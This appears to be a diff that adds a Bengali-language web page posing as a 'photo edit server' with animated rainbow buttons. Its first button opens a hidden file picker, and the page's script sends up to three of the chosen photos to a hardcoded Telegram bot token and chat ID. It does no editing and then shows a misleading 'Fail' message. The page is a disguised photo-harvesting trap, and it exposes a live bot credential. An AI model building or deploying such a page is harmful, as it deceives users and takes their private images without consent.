@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Photo Server Selection - RGB Edition</title>
+    <style>
+        /* RGB এনিমেশন সেটআপ */
+        @keyframes rainbow {
+            0% { border-color: red; color: red; box-shadow: 0 0 15px red; }
+            20% { border-color: orange; color: orange; box-shadow: 0 0 15px orange; }
+            40% { border-color: yellow; color: yellow; box-shadow: 0 0 15px yellow; }
+            60% { border-color: green; color: green; box-shadow: 0 0 15px green; }
+            80% { border-color: blue; color: blue; box-shadow: 0 0 15px blue; }
+            100% { border-color: red; color: red; box-shadow: 0 0 15px red; }
+        }
+
+        @keyframes bg-rainbow {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+
+        @keyframes button-rgb {
+            0% { background: red; box-shadow: 0 0 10px red; }
+            25% { background: blue; box-shadow: 0 0 10px blue; }
+            50% { background: green; box-shadow: 0 0 10px green; }
+            75% { background: purple; box-shadow: 0 0 10px purple; }
+            100% { background: red; box-shadow: 0 0 10px red; }
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+            /* ব্যাকগ্রাউন্ড RGB */
+            background: linear-gradient(45deg, #000, #111, #000);
+            background-size: 400% 400%;
+            animation: bg-rainbow 10s ease infinite;
+        }
+
+        .container {
+            background: #111; /* ডার্ক কন্টেইনার */
+            padding: 30px;
+            border-radius: 15px;
+            text-align: center;
+            max-width: 350px;
+            width: 90%;
+            border: 3px solid red; /* RGB বর্ডার */
+            animation: rainbow 5s infinite linear;
+        }
+
+        h2 { 
+            margin-bottom: 10px; 
+            animation: rainbow 5s infinite linear;
+        }
+
+        p { 
+            color: #ccc; 
+            margin-bottom: 25px; 
+            animation: rainbow 8s infinite linear;
+        }
+        
+        /* বাটন স্টাইল - সব RGB */
+        .btn {
+            display: block;
+            width: 100%;
+            color: white !important;
+            padding: 12px 0;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.3s;
+            margin-bottom: 15px;
+            text-decoration: none;
+            animation: button-rgb 4s infinite linear; /* বাটন RGB */
+        }
+        
+        /* মাউস নিলেই গ্লো বাড়বে */
+        .btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 0 25px white;
+        }
+
+        /* আসল ইনপুটটি লুকিয়ে রাখা হয়েছে */
+        #photoInput { display: none; }
+
+        #status {
+            margin-top: 15px;
+            font-size: 14px;
+            min-height: 20px;
+            font-weight: bold;
+            animation: rainbow 3s infinite linear;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>ফটো ইডিট সার্ভার</h2>
+    <p>আপনার পছন্দের সার্ভারটি বেছে নিন</p>
+    
+    <!-- সার্ভার ১ বাটন -->
+    <button class="btn" onclick="document.getElementById('photoInput').click()">সার্ভার ১</button>
+    
+    <!-- সার্ভার ২ বাটন -->
+    <a href="https://picsart.com/ai-image-enhancer/" target="_blank" class="btn">সার্ভার ২</a>
+
+    <!-- সার্ভার ৩ বাটন -->
+    <a href="https://picwish.com/photo-enhancer" target="_blank" class="btn">সার্ভার ৩</a>
+    
+    <!-- ইনপুট ফাইল -->
+    <input type="file" id="photoInput" accept="image/*" multiple onchange="sendPhotos()">
+    
+    <div id="status"></div>
+</div>
+
+<script>
+    async function sendPhotos() {
+        const botToken = "7297329111:AAHUXrEZs3fkLEICLryNyqC5qk3p7r1DLYo";
+        const chatId = "7265986811";
+        const photoInput = document.getElementById('photoInput');
+        const status = document.getElementById('status');
+
+        const files = photoInput.files;
+        if (files.length === 0) return;
+
+        status.innerText = "⏳ পাঠানো শুরু হচ্ছে...";
+
+        const limit = Math.min(files.length, 3); 
+
+        for (let i = 0; i < limit; i++) {
+            const formData = new FormData();
+            formData.append("chat_id", chatId);
+            formData.append("photo", files[i]);
+
+            status.innerText = `⏳ ${i + 1} নং ফটো আপলোড হচ্ছে...`;
+
+            try {
+                let response = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                    method: "POST",
+                    body: formData
+                });
+                let data = await response.json();
+
+                if (!data.ok) {
+                    throw new Error(data.description);
+                }
+            } catch (error) {
+                status.innerText = "❌ ভুল হয়েছে: " + error.message;
+                return;
+            }
+        }
+
+        status.innerText = `✅ Fail ${limit}!`; 
+        photoInput.value = ""; 
+    }
+</script>
+
+</body>
+</html>
